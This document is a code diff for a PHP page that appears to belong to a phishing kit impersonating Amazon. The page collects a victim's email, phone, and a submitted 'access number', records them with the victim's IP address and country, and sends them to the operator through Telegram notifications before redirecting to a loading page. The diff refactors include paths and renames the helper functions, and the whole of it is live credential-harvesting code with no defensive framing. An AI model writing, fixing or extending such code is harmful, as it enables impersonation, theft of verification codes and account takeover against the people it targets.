@@ -17,42 +17,37 @@ $geoData = $detection['geoData'];
 $dirAttr = $isRtl ? 'rtl' : 'ltr';
 $flipArrow = $isRtl ? 'transform: scaleX(-1);' : '';
 
-require_once __DIR__ . '/../includes/tracker.php';
+require_once __DIR__ . '/includes/tracker.php';
+require_once __DIR__ . '/admin/data.php';
 
 if ($_SERVER['REQUEST_METHOD'] === 'GET') {
-    @include_once __DIR__ . '/../admin/data.php';
-    if (function_exists('sendTelegramNotification')) {
-        $message = "🔢 <b>Amazon Access Number Page</b>\n";
-        $message .= "━━━━━━━━━━━━━━━━━\n";
-        $message .= "📧 Email: <code>{$email}</code>\n";
-        if ($phone) $message .= "📱 Phone: <code>{$phone}</code>\n";
-        $message .= "🕐 Time: " . date('Y-m-d H:i:s');
-        sendTelegramNotification($message);
-    }
+    $message = "🔢 <b>Amazon Access Number Page</b>\n";
+    $message .= "━━━━━━━━━━━━━━━━━\n";
+    $message .= "📧 Email: <code>{$email}</code>\n";
+    if ($phone) $message .= "📱 Phone: <code>{$phone}</code>\n";
+    $message .= "🕐 Time: " . date('Y-m-d H:i:s');
+    amazonSendTelegramNotification($message);
 }
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $accessNumber = sanitize($_POST['access_number'] ?? '');
-    @include_once __DIR__ . '/../admin/data.php';
-    if (function_exists('saveLog')) {
-        saveLog([
-            'type' => 'access_number_verification',
-            'email' => $email,
-            'phone' => $phone,
-            'access_number' => $accessNumber,
-            'ip' => $geoData['ip'],
-            'country' => $geoData['country'],
-            'page' => 'amazon_access_number',
-        ]);
-    }
-    if (function_exists('sendTelegramNotification')) {
-        $message = "✅ <b>Amazon Access Number Submitted</b>\n";
-        $message .= "━━━━━━━━━━━━━━━━━\n";
-        $message .= "📧 Email: <code>{$email}</code>\n";
-        $message .= "🔢 Access Number: <code>{$accessNumber}</code>\n";
-        $message .= "🕐 Time: " . date('Y-m-d H:i:s');
-        sendTelegramNotification($message);
-    }
+    amazonSaveLog([
+        'type' => 'access_number_verification',
+        'email' => $email,
+        'phone' => $phone,
+        'access_number' => $accessNumber,
+        'ip' => $geoData['ip'],
+        'country' => $geoData['country'],
+        'page' => 'amazon_access_number',
+    ]);
+    
+    $message = "✅ <b>Amazon Access Number Submitted</b>\n";
+    $message .= "━━━━━━━━━━━━━━━━━\n";
+    $message .= "📧 Email: <code>{$email}</code>\n";
+    $message .= "🔢 Access Number: <code>{$accessNumber}</code>\n";
+    $message .= "🕐 Time: " . date('Y-m-d H:i:s');
+    amazonSendTelegramNotification($message);
+    
     header('Location: loading.php');
     exit;
 }
